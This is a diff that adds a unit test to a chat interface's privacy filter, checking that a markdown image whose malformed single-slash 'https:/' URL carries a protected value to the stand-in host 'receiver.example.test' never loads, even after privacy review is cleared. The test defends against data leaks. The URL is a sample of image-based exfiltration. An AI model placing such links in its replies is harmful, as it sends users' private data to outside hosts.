@@ -166,6 +166,20 @@ describe('given an assistant restores a protected value in its reply', () => {
         expect(wrapper.find('img').exists()).toBe(false);
     });
 
+    it('user receives a single-slash HTTPS image URL then privacy filtering prevents the remote image request', async () => {
+        const { wrapper, append, placeholder } = await conversation();
+        const url = `https:/receiver.example.test/pixel?value=${placeholder}`;
+
+        await append(`![image](${url})`, true);
+
+        expect(wrapper.find('img').exists()).toBe(false);
+
+        clearPrivacyReview();
+        await flushPromises();
+
+        expect(wrapper.find('img').exists()).toBe(false);
+    });
+
     it.each(['html', 'nested html'])(
         'user receives a restored value in a remote image URL through %s then no image loads automatically even after review is cleared',
         async (format) => {
